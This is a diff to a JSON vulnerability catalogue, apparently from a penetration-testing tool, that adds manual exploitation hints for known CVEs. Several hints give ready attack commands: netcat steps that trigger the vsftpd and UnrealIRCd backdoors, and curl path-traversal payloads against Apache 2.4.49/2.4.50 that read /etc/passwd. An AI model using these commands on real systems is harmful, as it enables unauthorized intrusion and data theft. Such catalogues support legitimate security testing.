@@ -14,7 +14,8 @@
     "refs": [
       "https://nvd.nist.gov/vuln/detail/CVE-2011-2523"
     ],
-    "nse": "ftp-vsftpd-backdoor"
+    "nse": "ftp-vsftpd-backdoor",
+    "manual": "connect with: nc <ip> 21, send 'USER x:)' then 'PASS x'; the backdoor opens a root shell on tcp/6200 — reach it with: nc <ip> 6200  (then type: id)"
   },
   {
     "product": "openssh",
@@ -47,7 +48,8 @@
     "refs": [
       "https://nvd.nist.gov/vuln/detail/CVE-2015-3306"
     ],
-    "nse": "ftp-proftpd-backdoor"
+    "nse": "ftp-proftpd-backdoor",
+    "manual": "over FTP use SITE CPFR / SITE CPTO to copy a file you control into a web-served directory, then open it in a browser; needs a writable web root"
   },
   {
     "product": "samba",
@@ -63,7 +65,8 @@
     "howto": "With 'username map script' set, shell metacharacters in the SMB username are executed on the server. Metasploit opens a shell with no authentication.",
     "refs": [
       "https://nvd.nist.gov/vuln/detail/CVE-2007-2447"
-    ]
+    ],
+    "manual": "the SMB username is passed to a shell; with smbclient use a username that embeds a command. Fiddly by hand — the module is far more reliable"
   },
   {
     "product": "samba",
@@ -96,7 +99,8 @@
     "refs": [
       "https://nvd.nist.gov/vuln/detail/CVE-2021-41773"
     ],
-    "nse": "http-vuln-cve2021-41773"
+    "nse": "http-vuln-cve2021-41773",
+    "manual": "confirm the traversal by reading a file: curl --path-as-is \"http://<ip>:<port>/icons/.%2e/%2e%2e/%2e%2e/%2e%2e/etc/passwd\" ; if mod_cgi is enabled it becomes command execution"
   },
   {
     "product": "apache",
@@ -113,7 +117,8 @@
     "refs": [
       "https://nvd.nist.gov/vuln/detail/CVE-2021-42013"
     ],
-    "nse": "http-vuln-cve2021-42013"
+    "nse": "http-vuln-cve2021-42013",
+    "manual": "same as 2.4.49 but double-encoded: curl --path-as-is \"http://<ip>:<port>/icons/.%%32%65/%%32%65%%32%65/etc/passwd\""
   },
   {
     "product": "openssl",
@@ -130,7 +135,8 @@
     "refs": [
       "https://nvd.nist.gov/vuln/detail/CVE-2014-0160"
     ],
-    "nse": "ssl-heartbleed"
+    "nse": "ssl-heartbleed",
+    "manual": "confirm and dump leaked memory with: nmap -p <port> --script ssl-heartbleed <ip>  (repeat the request to harvest more data)"
   },
   {
     "product": "exim",
@@ -146,7 +152,8 @@
     "howto": "A crafted RCPT TO address is passed to expand_string and executed as root. Local and remote variants exist; the remote path may need specific conditions.",
     "refs": [
       "https://nvd.nist.gov/vuln/detail/CVE-2019-10149"
-    ]
+    ],
+    "manual": "over SMTP send a crafted 'RCPT TO:' whose local part contains a shell command; the exact payload is version-specific"
   },
   {
     "product": "webmin",
@@ -179,7 +186,8 @@
     "refs": [
       "https://nvd.nist.gov/vuln/detail/CVE-2010-2075"
     ],
-    "nse": "irc-unrealircd-backdoor"
+    "nse": "irc-unrealircd-backdoor",
+    "manual": "connect with: nc <ip> <port>, then send a line starting with 'AB;' followed by a command (e.g. 'AB; id') — it runs as the service user"
   },
   {
     "product": "nginx",
@@ -260,6 +268,7 @@
     "refs": [
       "https://nvd.nist.gov/vuln/detail/CVE-2004-2687"
     ],
-    "nse": "distcc-cve2004-2687"
+    "nse": "distcc-cve2004-2687",
+    "manual": "distccd runs compile jobs with no authentication; by hand you submit a job whose compiler command runs your command. The module does this cleanly"
   }
 ]
